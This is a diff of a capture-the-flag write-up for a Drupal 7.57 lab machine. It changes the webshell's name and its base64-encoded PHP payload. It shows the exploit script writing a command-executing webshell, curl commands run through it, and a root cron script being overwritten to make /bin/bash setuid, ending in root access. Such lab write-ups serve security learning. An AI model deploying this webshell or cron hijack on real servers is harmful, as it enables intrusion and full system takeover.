@@ -13,7 +13,7 @@ The box sits bridged on the same Wi-Fi as the host, so the router hands out its 
 ```mermaid
 flowchart LR
     A["Wi-Fi 2<br/>192.168.1.5/24"] -->|"ARP"| B["192.168.1.7<br/>Drupal 7.57"]
-    B -->|"seed user_pass<br/>then render name/#value"| C["www-data<br/>s.php"]
+    B -->|"seed user_pass<br/>then render name/#value"| C["www-data<br/>webshell.php"]
     C -->|"task.sh world-writable<br/>cron runs as root"| D["/bin/bash setuid"]
     D --> E["root"]
 ```
@@ -196,24 +196,24 @@ A command channel per request is enough for enumeration, but a webshell is easie
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ ./d7.py "echo PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOyA/Pg== | base64 -d > /var/www/html/s.php; ls -l /var/www/html/s.php"
--rw-r--r-- 1 www-data www-data 28 Dec  1 10:46 /var/www/html/s.php
+└─$ ./d7.py "echo PD9waHAKaWYoaXNzZXQoJF9HRVRbJ2NtZCddKSl7CiAgICBlY2hvICI8cHJlPiI7CiAgICBzeXN0ZW0oJF9HRVRbJ2NtZCddKTsKICAgIGVjaG8gIjwvcHJlPiI7Cn0KPz4= | base64 -d > /var/www/html/webshell.php; ls -l /var/www/html/webshell.php"
+-rw-r--r-- 1 www-data www-data 98 Dec  1 12:33 /var/www/html/webshell.php
 ```
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ curl -s -G http://192.168.1.7/s.php --data-urlencode "c=id; hostname"
+└─$ curl -s -G http://192.168.1.7/webshell.php --data-urlencode "cmd=id; hostname"
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
 chinese
 ```
 
-<img src="webshell-http.png" alt="Webshell running id as www-data over HTTP" width="100%">
+Every reply comes wrapped in `<pre>`, so the wrapper is left out from here on.
 
 The web folder also carries the machine's own hint:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ curl -s -G http://192.168.1.7/s.php --data-urlencode "c=cat /var/www/html/hint.txt"
+└─$ curl -s -G http://192.168.1.7/webshell.php --data-urlencode "cmd=cat /var/www/html/hint.txt"
 
 [Clue]
 1. Try brute-force the Drupal login page.
@@ -231,7 +231,7 @@ The user flag sits next to the web root:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ curl -s -G http://192.168.1.7/s.php --data-urlencode "c=cat /var/www/user.txt"
+└─$ curl -s -G http://192.168.1.7/webshell.php --data-urlencode "cmd=cat /var/www/user.txt"
 --- Objective Secured ---
 ```
 
@@ -241,7 +241,7 @@ The user flag sits next to the web root:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ curl -s -G http://192.168.1.7/s.php --data-urlencode "c=ls -la /opt; grep task /etc/crontab"
+└─$ curl -s -G http://192.168.1.7/webshell.php --data-urlencode "cmd=ls -la /opt; grep task /etc/crontab"
 total 12
 drwxr-xr-x  2 root root 4096 Sep 13 08:04 .
 drwxr-xr-x 30 root root 4096 Oct 29 21:02 ..
@@ -253,7 +253,7 @@ drwxr-xr-x 30 root root 4096 Oct 29 21:02 ..
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ curl -s -G http://192.168.1.7/s.php --data-urlencode "c=cat /opt/task.sh"
+└─$ curl -s -G http://192.168.1.7/webshell.php --data-urlencode "cmd=cat /opt/task.sh"
 #!/bin/bash
 ```
 
@@ -261,7 +261,7 @@ A reverse shell works, but the box does not need one. Turn `/bin/bash` setuid in
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ curl -s -G http://192.168.1.7/s.php --data-urlencode "c=printf '#!/bin/bash\nchmod +s /bin/bash\n' > /opt/task.sh; ls -l /opt/task.sh"
+└─$ curl -s -G http://192.168.1.7/webshell.php --data-urlencode "cmd=printf '#!/bin/bash\nchmod +s /bin/bash\n' > /opt/task.sh; ls -l /opt/task.sh"
 -rwxrwxrwx 1 root root 31 Dec  1 10:44 /opt/task.sh
 ```
 
@@ -269,7 +269,7 @@ Wait for the next minute tick, then check:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ curl -s -G http://192.168.1.7/s.php --data-urlencode "c=ls -l /bin/bash"
+└─$ curl -s -G http://192.168.1.7/webshell.php --data-urlencode "cmd=ls -l /bin/bash"
 -rwsr-sr-x 1 root root 1029624 Nov  6  2016 /bin/bash
 ```
 
@@ -277,7 +277,7 @@ Wait for the next minute tick, then check:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ curl -s -G http://192.168.1.7/s.php --data-urlencode "c=/bin/bash -p -c 'id; hostname'"
+└─$ curl -s -G http://192.168.1.7/webshell.php --data-urlencode "cmd=/bin/bash -p -c 'id; hostname'"
 uid=33(www-data) gid=33(www-data) euid=0(root) egid=0(root) groups=0(root),33(www-data)
 chinese
 ```
@@ -288,11 +288,11 @@ chinese
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ curl -s -G http://192.168.1.7/s.php --data-urlencode "c=cat /var/www/user.txt"
+└─$ curl -s -G http://192.168.1.7/webshell.php --data-urlencode "cmd=cat /var/www/user.txt"
 --- Objective Secured ---
 
 ┌──(nothspec㉿Nothspec)-[~]
-└─$ curl -s -G http://192.168.1.7/s.php --data-urlencode "c=/bin/bash -p -c 'cat /root/root.txt'"
+└─$ curl -s -G http://192.168.1.7/webshell.php --data-urlencode "cmd=/bin/bash -p -c 'cat /root/root.txt'"
 --- Objective Secured ---
 ```
 
